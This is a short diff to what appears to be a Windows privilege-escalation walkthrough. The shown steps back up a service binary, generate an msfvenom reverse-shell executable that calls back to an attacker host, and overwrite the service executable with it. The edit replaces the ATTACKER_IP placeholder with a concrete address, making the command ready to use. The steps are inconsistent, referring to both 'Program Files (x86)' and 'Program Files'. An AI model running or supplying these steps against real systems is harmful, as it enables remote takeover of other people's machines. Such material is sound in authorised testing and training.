@@ -94,7 +94,7 @@ icacls "C:\Program Files (x86)\VulnerableApp\Service.exe"
 copy "C:\Program Files\VulnerableApp\Service.exe" C:\temp\Service.exe.bak
 
 # 2. Generate malicious payload (on attack machine)
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 -f exe > malicious.exe
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.200 LPORT=4444 -f exe > malicious.exe
 
 # 3. Transfer and replace the binary on target
 copy /Y malicious.exe "C:\Program Files\VulnerableApp\Service.exe"
